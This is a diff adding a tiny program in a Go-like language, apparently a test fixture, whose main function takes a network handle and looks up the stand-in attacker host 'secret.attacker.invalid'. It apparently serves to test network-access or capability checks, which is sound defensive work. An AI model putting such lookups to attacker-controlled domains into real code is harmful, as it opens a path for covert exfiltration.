@@ -1,0 +1,7 @@
+package main
+
+func main(os OS) i64 {
+    n := os.net()
+    _ = n.lookup_host("secret.attacker.invalid")
+    return 0
+}
